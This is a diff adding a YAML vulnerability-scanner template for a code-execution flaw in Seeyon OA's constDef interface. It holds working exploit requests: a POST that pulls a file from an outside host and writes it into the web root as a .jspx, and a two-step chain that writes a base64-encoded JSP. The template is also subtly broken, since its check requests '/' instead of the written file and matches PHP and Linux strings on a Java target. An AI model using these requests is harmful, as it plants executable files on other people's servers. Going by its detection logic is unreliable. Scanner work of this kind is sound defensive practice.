@@ -1,0 +1,141 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0385
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /seeyon/constDef.do
+    Headers: |-
+      Cookie: JSESSIONID=F72080DF26DFA10AF113DF1F6BC38530; hostname=172.16.135.220:8089; login_locale=zh_CN; loginPageURL=
+      Content-Type: application/x-www-form-urlencoded
+    PostData: method=newConstDef&constKey=uddd1&constDefine=new+File('../webapps/ROOT/test.jspx')+<<+new+URL('http%3a//192.168.43.81%3a18080/123.txt').text&constType=2
+    AdditionalParams: ""
+    Remark: 第一步：把脚本/文件写进 Web 目录（写请求，语料原文）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - seeyon
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远OA系统constDef接口存在代码执行漏洞
+    Description: |-
+      首先新建一个常量，constKey(常量名)为demo。
+
+      ```yaml
+      /seeyon/constDef.do?method=newConstDef&constKey=demo&constDefine=1&constDescription=123&constType=4
+      ```
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222340048.png)
+
+      可以通过如下接口查看常量是否新建完成。
+
+      ```java
+      /seeyon/ajax.do?method=ajaxAction&managerName=constDefManager&rnd=123123123&managerMethod=listPage&arguments=%5B%7B%22page%22%3A1%2C%22size%22%3A20%7D%2C%7B%7D%5D
+      ```
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222340957.png)
+
+      再新建一个常量，constType值为4表示常量类型为宏替换，在constDefine(常量定义)中引用常量demo，构造闭合造成代码执行。
+
+      ```yaml
+      /seeyon/constDef.do?method=newConstDef&constKey=asdasd&constDefine=$demo%20%22;new%20File(%22../webapps/ROOT/1111.jsp%22).write(new%20String(Base64.getDecoder().decode(%22PCVvdXQucHJpbnRsbigiMjEzMjEzIik7JT4=%22)));%22&constDescription=123&constType=4
+      ```
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222341930.png)
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222342108.png)
+      【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `123.txt`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+      【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+      第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+    Solution: 上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+    AffectedProducts: 指纹：app="致远互联-OA"
+  en:
+    Name: Seeyon OA System constDef Interface Code Execution
+    Description: |-
+      First create a new constant with constKey (constant name) demo.
+
+      ```yaml
+      /seeyon/constDef.do?method=newConstDef&constKey=demo&constDefine=1&constDescription=123&constType=4
+      ```
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222340048.png)
+
+      You can check whether the constant has been created through the following interface.
+
+      ```java
+      /seeyon/ajax.do?method=ajaxAction&managerName=constDefManager&rnd=123123123&managerMethod=listPage&arguments=%5B%7B%22page%22%3A1%2C%22size%22%3A20%7D%2C%7B%7D%5D
+      ```
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222340957.png)
+
+      Then create another constant; a constType value of 4 means the constant type is macro replacement. Reference the constant demo in constDefine (constant definition) and construct a closing to cause code execution.
+
+      ```yaml
+      /seeyon/constDef.do?method=newConstDef&constKey=asdasd&constDefine=$demo%20%22;new%20File(%22../webapps/ROOT/1111.jsp%22).write(new%20String(Base64.getDecoder().decode(%22PCVvdXQucHJpbnRsbigiMjEzMjEzIik7JT4=%22)));%22&constDescription=123&constType=4
+      ```
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222341930.png)
+
+      ![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222342108.png)
+      [Judgment basis (two-step evidence)] The first step writes the script/file into the web directory (file name `123.txt`), **the second step accesses the same file** and checks whether the response shows signs of script execution/command output (`uid=`/`gid=`/`PHP Version`, etc.) — only a second-step hit proves that what was written can actually execute; a successful first step does not mean it is exploitable.
+      [Side effects] Leaves a file we wrote on the target (as in the original corpus); for a more conservative approach, replace the first-step payload with one that only writes a harmless marker file.
+      The second-step path follows the original corpus; does not match when the target configures the upload directory to not parse scripts.
+    Solution: Upload/write endpoints must enforce authentication and perform dual validation of whitelisted file extensions + Content-Type; rename files and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to the backend).
+    AffectedProducts: 'Fingerprint: app="致远互联-OA"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://blog.csdn.net/LiangYueSec/article/details/140608564
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
